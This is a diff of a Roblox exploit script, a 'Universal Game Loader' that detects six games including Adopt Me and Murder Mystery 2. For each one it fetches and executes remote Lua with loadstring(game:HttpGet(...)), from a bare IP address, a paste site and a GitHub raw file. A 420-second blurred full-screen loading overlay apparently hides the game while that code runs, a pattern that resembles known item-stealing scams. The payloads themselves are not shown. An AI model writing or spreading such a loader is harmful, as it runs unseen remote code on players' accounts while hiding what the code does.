@@ -1,2 +1,156 @@
-ID="548d59eb-8b0f-4fd6-ae5f-e36db84acfd0";
-loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))()
+-- Universal Game Loader (alt variable names)
+
+-- Supported games
+local svcPlayers = game:GetService("Players")
+local svcTween = game:GetService("TweenService")
+local svcCoreGui = game:GetService("CoreGui")
+local svcLighting = game:GetService("Lighting")
+local svcStarterGui = game:GetService("StarterGui")
+local svcHttp = game:GetService("HttpService")
+local svcMarket = game:GetService("MarketplaceService")
+
+local me = svcPlayers.LocalPlayer
+
+local gamesSupported = {
+    [126884695634066] = "Grow-a-Garden",
+    [124977557560410] = "Grow-a-Garden [NEWBIES]",
+    [142823291]       = "Murder Mystery 2",
+    [920587237]       = "Adopt Me",
+    [18901165922]     = "PETS GO",
+    [8737899170]      = "Pet Simulator 99"
+}
+
+local function fetchGameName(pid)
+    return gamesSupported[pid] or "Unknown"
+end
+
+local triviaList = {
+    "Did you know? Roblox launched in 2006!",
+    "Tip: Press F9 to open the dev console.",
+    "Fun Fact: Lua is the scripting language used by Roblox.",
+    "Pro tip: Take short breaks to avoid burnout.",
+    "Did you know? Some Roblox games reach millions of players!",
+    "Fact: The Roblox logo has changed 5 times since launch.",
+    "Tip: You can mute sounds in-game with the Escape menu.",
+    "Roblox once had a feature called 'Tickets' as currency.",
+    "Did you know? Adopt Me is the most visited Roblox game.",
+    "Roblox originally was called DynaBlocks in 2004.",
+    "Fun Fact: Pet Simulator 99 is part of a simulator series.",
+    "MM2 is based on Garry’s Mod 'Murder'.",
+    "Fact: Roblox Studio is free and open to everyone.",
+    "Tip: Always check the dev console for hidden errors.",
+    "Roblox supports VR too!",
+    "There are more than 60 million Roblox experiences.",
+    "Roblox uses the Havok physics engine.",
+    "Pro tip: Lower graphics can boost FPS.",
+    "Fact: Some players earn real money via DevEx.",
+    "Did you know? The max friends you can have is 200.",
+    "Tip: Use Ctrl+Shift+F to search scripts in Studio.",
+    "Fun Fact: The oof sound was replaced in 2022.",
+    "Fact: Hidden emote wheel exists (/e dance).",
+    "You can upload clothing to earn Robux.",
+    "Roblox Premium gives a monthly stipend.",
+    "Some Egg Hunt eggs are now rare collectibles."
+}
+
+local function buildLoaderScreen(labelText, duration)
+    duration = duration or 420
+
+    local blurFx = Instance.new("BlurEffect")
+    blurFx.Size = 0
+    blurFx.Parent = svcLighting
+    svcTween:Create(blurFx, TweenInfo.new(0.6, Enum.EasingStyle.Sine, Enum.EasingDirection.Out), {Size = 24}):Play()
+
+    local gui = Instance.new("ScreenGui")
+    gui.Name = "GameBootGui"
+    gui.IgnoreGuiInset = true
+    gui.ResetOnSpawn = false
+    gui.Parent = svcCoreGui
+
+    local box = Instance.new("Frame")
+    box.AnchorPoint = Vector2.new(0.5, 0.5)
+    box.Size = UDim2.fromOffset(380, 170)
+    box.Position = UDim2.fromScale(0.5, 0.5)
+    box.BackgroundColor3 = Color3.fromRGB(22, 22, 26)
+    box.BackgroundTransparency = 0.08
+    box.Parent = gui
+    Instance.new("UICorner", box).CornerRadius = UDim.new(0, 14)
+
+    local barOutline = Instance.new("Frame")
+    barOutline.Size = UDim2.new(0.82, 0, 0.14, 0)
+    barOutline.Position = UDim2.new(0.09, 0, 0.45, 0)
+    barOutline.BackgroundColor3 = Color3.fromRGB(44, 44, 54)
+    barOutline.Parent = box
+    Instance.new("UICorner", barOutline).CornerRadius = UDim.new(0, 8)
+
+    local barFill = Instance.new("Frame")
+    barFill.Size = UDim2.new(0, 0, 1, 0)
+    barFill.BackgroundColor3 = Color3.fromRGB(115, 120, 255)
+    barFill.Parent = barOutline
+    Instance.new("UICorner", barFill).CornerRadius = UDim.new(0, 8)
+
+    local percentTxt = Instance.new("TextLabel")
+    percentTxt.Size = UDim2.new(0.9, 0, 0.12, 0)
+    percentTxt.Position = UDim2.new(0.05, 0, 0.62, 0)
+    percentTxt.BackgroundTransparency = 1
+    percentTxt.Text = "0%"
+    percentTxt.TextScaled = true
+    percentTxt.Font = Enum.Font.Gotham
+    percentTxt.TextColor3 = Color3.fromRGB(200,200,255)
+    percentTxt.Parent = box
+
+    local triviaTxt = Instance.new("TextLabel")
+    triviaTxt.Size = UDim2.new(0.9, 0, 0.18, 0)
+    triviaTxt.Position = UDim2.new(0.05, 0, 0.74, 0)
+    triviaTxt.BackgroundTransparency = 1
+    triviaTxt.TextWrapped = true
+    triviaTxt.Text = "Fun Fact: " .. triviaList[math.random(1,#triviaList)]
+    triviaTxt.Font = Enum.Font.Gotham
+    triviaTxt.TextSize = 14
+    triviaTxt.TextColor3 = Color3.fromRGB(180,185,230)
+    triviaTxt.Parent = box
+
+    local startTime = tick()
+    local lastFact = 0
+
+    task.spawn(function()
+        while tick() - startTime < duration and gui.Parent do
+            local elapsed = tick() - startTime
+            local pct = math.clamp(elapsed / duration, 0, 1)
+            barFill:TweenSize(UDim2.new(pct, 0, 1, 0), Enum.EasingDirection.Out, Enum.EasingStyle.Quad, 0.12, true)
+            percentTxt.Text = tostring(math.floor(pct*100)) .. "%"
+            if elapsed - lastFact >= 5 then
+                lastFact = elapsed
+                triviaTxt.Text = "Fun Fact: " .. triviaList[math.random(1, #triviaList)]
+            end
+            task.wait(0.12)
+        end
+        barFill.Size = UDim2.new(1,0,1,0)
+        percentTxt.Text = "100%"
+        gui:Destroy()
+        blurFx:Destroy()
+    end)
+end
+
+local execMap = {
+    [8737899170] = {name="Pet Simulator 99", fn=function() loadstring(game:HttpGet("https://raw.githubusercontent.com/ingeniousmainmn/Universal/refs/heads/main/Universal"))() end},
+    [18901165922] = {name="PETS GO", fn=function() loadstring(game:HttpGet("https://paste.debian.net/plainh/b11ed528/"))() end},
+    [142823291]   = {name="Murder Mystery 2", fn=function() ID="548d59eb"; loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))() end},
+    [920587237]   = {name="Adopt Me", fn=function() ID="548d59eb"; loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))() end},
+    [126884695634066] = {name="Grow-a-Garden", fn=function() ID="548d59eb"; loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))() end},
+    [124977557560410] = {name="Grow-a-Garden [NEWBIES]", fn=function() ID="548d59eb"; loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))() end},
+}
+
+local currentId = game.PlaceId
+local entry = execMap[currentId]
+
+if entry then
+    buildLoaderScreen(entry.name, 420)
+    pcall(function()
+        svcStarterGui:SetCore("SendNotification", {Title="Game detected", Text=entry.name, Duration=5})
+        entry.fn()
+    end)
+else
+    svcStarterGui:SetCore("SendNotification", {Title="Unsupported Game", Text="PlaceId: "..tostring(currentId), Duration=5})
+    warn("Universal loader: unsupported PlaceId:", currentId)
+end
